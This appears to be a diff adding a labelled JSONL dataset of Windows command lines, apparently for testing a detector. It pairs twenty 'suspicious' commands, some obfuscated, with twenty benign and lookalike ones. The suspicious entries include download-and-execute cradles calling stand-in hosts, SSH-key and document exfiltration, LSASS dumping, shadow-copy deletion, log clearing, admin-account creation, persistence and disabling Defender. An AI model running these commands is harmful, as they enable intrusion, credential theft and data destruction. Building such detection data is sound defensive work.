@@ -1,0 +1,40 @@
+{"id":"s01","label":"suspicious","group":"plain","command":"powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADIALgAwAC4AMgAuADEAMAAvAGEALgBwAHMAMQAnACkA"}
+{"id":"s02","label":"suspicious","group":"plain","command":"powershell -c \"IEX (New-Object Net.WebClient).DownloadString('http://192.0.2.10/a.ps1')\""}
+{"id":"s03","label":"suspicious","group":"plain","command":"certutil.exe -urlcache -split -f http://192.0.2.10/p.exe C:\\Users\\Public\\p.exe"}
+{"id":"s04","label":"suspicious","group":"plain","command":"mshta.exe http://192.0.2.10/run.hta"}
+{"id":"s05","label":"suspicious","group":"plain","command":"regsvr32.exe /s /n /u /i:http://192.0.2.10/file.sct scrobj.dll"}
+{"id":"s06","label":"suspicious","group":"plain","command":"bitsadmin /transfer job /download /priority high http://192.0.2.10/u.exe C:\\Users\\Public\\u.exe"}
+{"id":"s07","label":"suspicious","group":"plain","command":"vssadmin.exe delete shadows /all /quiet"}
+{"id":"s08","label":"suspicious","group":"plain","command":"wevtutil cl Security"}
+{"id":"s09","label":"suspicious","group":"plain","command":"net user support_svc P@ssw0rd123 /add && net localgroup administrators support_svc /add"}
+{"id":"s10","label":"suspicious","group":"plain","command":"rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 624 C:\\Users\\Public\\l.dmp full"}
+{"id":"s11","label":"suspicious","group":"evasive","command":"pwsh -nop -w 1 -e SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADIALgAwAC4AMgAuADEAMAAvAGEALgBwAHMAMQAnACkA"}
+{"id":"s12","label":"suspicious","group":"evasive","command":"cmd /c c^e^r^t^u^t^i^l -url^cache -sp^lit -f http://192.0.2.10/p.e^xe %TEMP%\\p.exe"}
+{"id":"s13","label":"suspicious","group":"evasive","command":"powershell -c \"$u='http://192.0.2.10/'+'b.ps1'; & ([scriptblock]::Create((iwr $u -UseBasicParsing).Content))\""}
+{"id":"s14","label":"suspicious","group":"evasive","command":"wmic process call create \"powershell -w hidden -c iwr http://192.0.2.10/x -OutFile $env:TEMP\\x.exe; Start-Process $env:TEMP\\x.exe\""}
+{"id":"s15","label":"suspicious","group":"evasive","command":"schtasks /create /tn \"MicrosoftEdgeUpdateTaskCore\" /tr \"C:\\Users\\Public\\Libraries\\edge.exe\" /sc onlogon /rl highest /f"}
+{"id":"s16","label":"suspicious","group":"evasive","command":"reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v WindowsDefenderUpdate /t REG_SZ /d \"C:\\Users\\Public\\Libraries\\wdupdate.exe\" /f"}
+{"id":"s17","label":"suspicious","group":"evasive","command":"bcdedit /set {default} recoveryenabled No & bcdedit /set {default} bootstatuspolicy ignoreallfailures"}
+{"id":"s18","label":"suspicious","group":"evasive","command":"curl.exe -s -X POST -F \"f=@C:\\Users\\dev\\.ssh\\id_ed25519\" https://203.0.113.50/upload"}
+{"id":"s19","label":"suspicious","group":"evasive","command":"powershell -c \"Compress-Archive $env:USERPROFILE\\Documents C:\\Users\\Public\\d.zip; Invoke-RestMethod -Method Put -InFile C:\\Users\\Public\\d.zip https://203.0.113.50/d\""}
+{"id":"s20","label":"suspicious","group":"evasive","command":"Set-MpPreference -DisableRealtimeMonitoring $true -ExclusionPath C:\\Users\\Public"}
+{"id":"b01","label":"benign","group":"ordinary","command":"dotnet build -c Release src\\Contoso.Billing.sln"}
+{"id":"b02","label":"benign","group":"ordinary","command":"git clone https://github.com/dotnet/runtime.git"}
+{"id":"b03","label":"benign","group":"ordinary","command":"npm ci --no-audit --no-fund"}
+{"id":"b04","label":"benign","group":"ordinary","command":"winget upgrade --all --silent"}
+{"id":"b05","label":"benign","group":"ordinary","command":"robocopy C:\\Projects D:\\Backup\\Projects /MIR /R:1 /W:1 /LOG:D:\\Backup\\robocopy.log"}
+{"id":"b06","label":"benign","group":"ordinary","command":"Get-ChildItem -Path C:\\Logs -Filter *.log | Where-Object LastWriteTime -lt (Get-Date).AddDays(-30) | Remove-Item"}
+{"id":"b07","label":"benign","group":"ordinary","command":"ipconfig /flushdns"}
+{"id":"b08","label":"benign","group":"ordinary","command":"sc query wuauserv"}
+{"id":"b09","label":"benign","group":"ordinary","command":"docker compose up -d --build"}
+{"id":"b10","label":"benign","group":"ordinary","command":"Test-NetConnection sql01.contoso.local -Port 1433"}
+{"id":"b11","label":"benign","group":"lookalike","command":"certutil -hashfile C:\\Downloads\\installer.msi SHA256"}
+{"id":"b12","label":"benign","group":"lookalike","command":"bitsadmin /list /allusers /verbose"}
+{"id":"b13","label":"benign","group":"lookalike","command":"wevtutil qe Security /c:20 /rd:true /f:text"}
+{"id":"b14","label":"benign","group":"lookalike","command":"vssadmin list shadows"}
+{"id":"b15","label":"benign","group":"lookalike","command":"schtasks /create /tn \"Nightly backup\" /tr \"powershell.exe -NoProfile -File C:\\Scripts\\backup.ps1\" /sc daily /st 02:00"}
+{"id":"b16","label":"benign","group":"lookalike","command":"reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v OneDrive /t REG_SZ /d \"\\\"C:\\Program Files\\Microsoft OneDrive\\OneDrive.exe\\\" /background\" /f"}
+{"id":"b17","label":"benign","group":"lookalike","command":"powershell.exe -NoProfile -NonInteractive -EncodedCommand RwBlAHQALQBTAGUAcgB2AGkAYwBlACAALQBOAGEAbQBlACAAUwBwAG8AbwBsAGUAcgAgAHwAIABTAGUAbABlAGMAdAAtAE8AYgBqAGUAYwB0ACAAUwB0AGEAdAB1AHMA"}
+{"id":"b18","label":"benign","group":"lookalike","command":"rundll32.exe printui.dll,PrintUIEntry /in /n \"\\\\print01\\Floor2-Color\""}
+{"id":"b19","label":"benign","group":"lookalike","command":"Invoke-WebRequest -Uri https://dot.net/v1/dotnet-install.ps1 -OutFile dotnet-install.ps1"}
+{"id":"b20","label":"benign","group":"lookalike","command":"net localgroup \"Remote Desktop Users\" CONTOSO\\helpdesk /add"}
